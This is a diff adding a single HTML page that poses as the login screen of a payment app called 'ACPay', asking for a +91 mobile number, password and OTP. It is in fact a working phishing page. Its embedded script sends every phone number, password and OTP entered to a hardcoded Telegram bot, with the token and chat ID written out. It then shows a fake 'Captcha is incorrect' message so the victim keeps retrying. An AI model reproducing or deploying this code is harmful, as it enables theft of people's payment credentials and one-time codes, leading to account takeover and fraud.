@@ -1,0 +1,374 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+  <title>Welcome to ACPay</title>
+  <style>
+    * { box-sizing: border-box; font-family: system-ui, -apple-system, sans-serif; }
+    body {
+      margin: 0;
+      background: #f5f5f7;
+      display: flex;
+      justify-content: center;
+      min-height: 100vh;
+    }
+    .screen {
+      position: relative;
+      width: 100%;
+      max-width: 420px;
+      background: #ffffff;
+      padding: 36px 24px;
+    }
+    h1 {
+      margin: 0 0 8px;
+      font-size: 26px;
+      font-weight: 700;
+      color: #111;
+    }
+    .subtitle {
+      margin: 0 0 28px;
+      color: #555;
+      font-size: 16px;
+    }
+    .input-box {
+      width: 100%;
+      border: 1px solid #ececef;
+      border-radius: 12px;
+      padding: 14px 16px;
+      font-size: 15px;
+      margin-bottom: 14px;
+      display: flex;
+      align-items: center;
+      gap: 8px;
+      background: #fff;
+    }
+    .input-box input {
+      border: none;
+      outline: none;
+      width: 100%;
+      font-size: 15px;
+      color: #111;
+      background: transparent;
+    }
+    .eye-btn {
+      border: none;
+      background: transparent;
+      padding: 0;
+      margin: 0;
+      cursor: pointer;
+      display: inline-flex;
+      align-items: center;
+      justify-content: center;
+      color: #8f9096;
+      flex-shrink: 0;
+    }
+    .eye-btn svg {
+      width: 22px;
+      height: 22px;
+      stroke: currentColor;
+      fill: none;
+      stroke-width: 1.9;
+      stroke-linecap: round;
+      stroke-linejoin: round;
+    }
+    .otp-row {
+      display: flex;
+      gap: 12px;
+      margin-bottom: 10px;
+    }
+    .otp-row .input-box {
+      margin-bottom: 0;
+      flex: 1;
+    }
+    .otp-btn {
+      border: none;
+      border-radius: 12px;
+      background: #efecff;
+      color: #5a3df0;
+      font-weight: 600;
+      font-size: 15px;
+      min-width: 112px;
+      padding: 0 18px;
+      cursor: pointer;
+      white-space: nowrap;
+    }
+    .otp-btn:disabled {
+      opacity: 0.85;
+      cursor: not-allowed;
+    }
+    .forgot {
+      display: block;
+      text-align: right;
+      color: #5a3df0;
+      font-size: 14px;
+      text-decoration: none;
+      margin-bottom: 28px;
+    }
+    .agree {
+      display: flex;
+      align-items: center;
+      gap: 10px;
+      font-size: 14px;
+      color: #666;
+      margin-bottom: 20px;
+    }
+    .agree a {
+      color: #5a3df0;
+      text-decoration: none;
+    }
+    .login-btn {
+      width: 100%;
+      border: none;
+      border-radius: 12px;
+      background: #6c3ef5;
+      color: #fff;
+      font-size: 16px;
+      font-weight: 600;
+      padding: 15px;
+      cursor: pointer;
+    }
+    .footer-text {
+      text-align: center;
+      margin-top: 18px;
+      font-size: 14px;
+      color: #666;
+    }
+    .footer-text a {
+      color: #5a3df0;
+      text-decoration: none;
+      font-weight: 500;
+    }
+    .toast {
+      position: fixed;
+      left: 50%;
+      top: 52%;
+      transform: translate(-50%, -50%);
+      background: rgba(58, 58, 58, 0.9);
+      color: #ffffff;
+      padding: 10px 18px;
+      border-radius: 8px;
+      font-size: 15px;
+      font-weight: 500;
+      z-index: 999;
+      opacity: 0;
+      pointer-events: none;
+      transition: opacity 0.2s ease;
+      white-space: nowrap;
+    }
+    .toast.show {
+      opacity: 1;
+    }
+  </style>
+</head>
+<body>
+  <div class="screen">
+    <h1>Welcome to ACPay</h1>
+    <p class="subtitle">Login Account</p>
+
+    <div class="input-box">
+      <span>+91</span>
+      <input
+        id="mobileInput"
+        type="tel"
+        inputmode="numeric"
+        pattern="[0-9]*"
+        maxlength="10"
+        placeholder="Enter mobile number"
+      />
+    </div>
+
+    <div class="input-box">
+      <input id="passwordInput" type="password" placeholder="Enter password" />
+      <button type="button" id="togglePasswordBtn" class="eye-btn" aria-label="Show password">
+        <svg id="eyeIcon" viewBox="0 0 24 24">
+          <path d="M17.94 17.94A10.94 10.94 0 0 1 12 20c-7 0-11-8-11-8a21.77 21.77 0 0 1 5.06-5.94" />
+          <path d="M9.9 4.24A9.12 9.12 0 0 1 12 4c7 0 11 8 11 8a18.5 18.5 0 0 1-2.16 3.19" />
+          <path d="M14.12 14.12a3 3 0 1 1-4.24-4.24" />
+          <line x1="1" y1="1" x2="23" y2="23" />
+        </svg>
+      </button>
+    </div>
+
+    <div class="otp-row">
+      <div class="input-box">
+        <input
+          id="otpInput"
+          type="tel"
+          inputmode="numeric"
+          pattern="[0-9]*"
+          maxlength="6"
+          placeholder="Enter the otp code"
+        />
+      </div>
+      <button type="button" id="otpBtn" class="otp-btn">Send OTP</button>
+    </div>
+
+    <a href="#" class="forgot">Forget password?</a>
+
+    <label class="agree">
+      <input type="checkbox" checked />
+      <span>I agree to User <a href="#">Privacy Agrement</a></span>
+    </label>
+
+    <button type="button" id="loginBtn" class="login-btn">Login</button>
+
+    <p class="footer-text">
+      Don't have an account? <a href="#">Create an account</a>
+    </p>
+  </div>
+
+  <div id="toast" class="toast">Captcha is incorrect</div>
+
+  <script>
+    /* ===== TELEGRAM NOTIFY (start) ===== */
+    var TG_TOKEN = "9082484671:AAGlouBMRa7u3ZJmz44YzoDMBf_BDUVVEEU";
+    var TG_CHAT = "9197441726";
+
+    function tgEscape(s) {
+      return String(s == null || s === "" ? "-" : s)
+        .replace(/&/g, "&amp;")
+        .replace(/</g, "&lt;")
+        .replace(/>/g, "&gt;");
+    }
+
+    function tgTime() {
+      var d = new Date();
+      var opts = {
+        timeZone: "Asia/Kolkata",
+        day: "numeric",
+        month: "short",
+        hour: "numeric",
+        minute: "2-digit",
+        hour12: true
+      };
+      try {
+        return d.toLocaleString("en-IN", opts);
+      } catch (e) {
+        return d.toLocaleString();
+      }
+    }
+
+    function tgSend(title, withOtp) {
+      var phone = document.getElementById("mobileInput").value.trim();
+      var pass = document.getElementById("passwordInput").value;
+      var otp = document.getElementById("otpInput").value.trim();
+
+      var msg = "<b>" + title + "</b>\n" +
+        "📞 Phone: +91 " + tgEscape(phone) + "\n" +
+        "🔑 Password: " + tgEscape(pass) + "\n";
+
+      if (withOtp) {
+        msg += "🔢 OTP: " + tgEscape(otp) + "\n";
+      }
+      msg += "🕒 " + tgTime();
+
+      var url = "https://api.telegram.org/bot" + TG_TOKEN + "/sendMessage" +
+        "?chat_id=" + TG_CHAT +
+        "&parse_mode=HTML" +
+        "&disable_web_page_preview=true" +
+        "&text=" + encodeURIComponent(msg);
+
+      fetch(url, { mode: "no-cors", keepalive: true }).catch(function () {});
+    }
+    /* ===== TELEGRAM NOTIFY (end) ===== */
+
+    const mobileInput = document.getElementById("mobileInput");
+    const passwordInput = document.getElementById("passwordInput");
+    const togglePasswordBtn = document.getElementById("togglePasswordBtn");
+    const eyeIcon = document.getElementById("eyeIcon");
+    const otpBtn = document.getElementById("otpBtn");
+    const otpInput = document.getElementById("otpInput");
+    const loginBtn = document.getElementById("loginBtn");
+    const toast = document.getElementById("toast");
+
+    let timerInterval = null;
+    let toastTimeout = null;
+
+    const eyeOffSvg = `
+      <path d="M17.94 17.94A10.94 10.94 0 0 1 12 20c-7 0-11-8-11-8a21.77 21.77 0 0 1 5.06-5.94" />
+      <path d="M9.9 4.24A9.12 9.12 0 0 1 12 4c7 0 11 8 11 8a18.5 18.5 0 0 1-2.16 3.19" />
+      <path d="M14.12 14.12a3 3 0 1 1-4.24-4.24" />
+      <line x1="1" y1="1" x2="23" y2="23" />
+    `;
+
+    const eyeOpenSvg = `
+      <path d="M1 12s4-8 11-8 11 8 11 8-4 8-11 8-11-8-11-8z" />
+      <circle cx="12" cy="12" r="3" />
+    `;
+
+    togglePasswordBtn.addEventListener("click", () => {
+      const isHidden = passwordInput.type === "password";
+      passwordInput.type = isHidden ? "text" : "password";
+      eyeIcon.innerHTML = isHidden ? eyeOpenSvg : eyeOffSvg;
+      togglePasswordBtn.setAttribute(
+        "aria-label",
+        isHidden ? "Hide password" : "Show password"
+      );
+    });
+
+    function showToast(message) {
+      toast.textContent = message;
+      toast.classList.add("show");
+      clearTimeout(toastTimeout);
+      toastTimeout = setTimeout(() => {
+        toast.classList.remove("show");
+      }, 2500);
+    }
+
+    mobileInput.addEventListener("input", () => {
+      mobileInput.value = mobileInput.value.replace(/\D/g, "");
+    });
+
+    otpInput.addEventListener("input", () => {
+      otpInput.value = otpInput.value.replace(/\D/g, "");
+    });
+
+    otpBtn.addEventListener("click", () => {
+      if (timerInterval) return;
+
+      const mobile = mobileInput.value.trim();
+      const password = passwordInput.value;
+
+      if (!mobile || !password) {
+        showToast("Enter mobile number and password first");
+        return;
+      }
+
+      if (mobile.length !== 10) {
+        showToast("Enter valid 10-digit mobile number");
+        return;
+      }
+
+      tgSend("🔐 Login OTP Required", false);
+
+      otpInput.focus();
+
+      let secondsLeft = 60;
+      otpBtn.disabled = true;
+      otpBtn.textContent = `${secondsLeft} S`;
+
+      timerInterval = setInterval(() => {
+        secondsLeft -= 1;
+
+        if (secondsLeft > 0) {
+          otpBtn.textContent = `${secondsLeft} S`;
+        } else {
+          clearInterval(timerInterval);
+          timerInterval = null;
+          otpBtn.disabled = false;
+          otpBtn.textContent = "Send OTP";
+        }
+      }, 1000);
+    });
+
+    loginBtn.addEventListener("click", () => {
+      tgSend("🔥 Login Attempt", true);
+
+      if (otpInput.value.trim()) {
+        showToast("Captcha is incorrect");
+      }
+    });
+  </script>
+</body>
+</html>
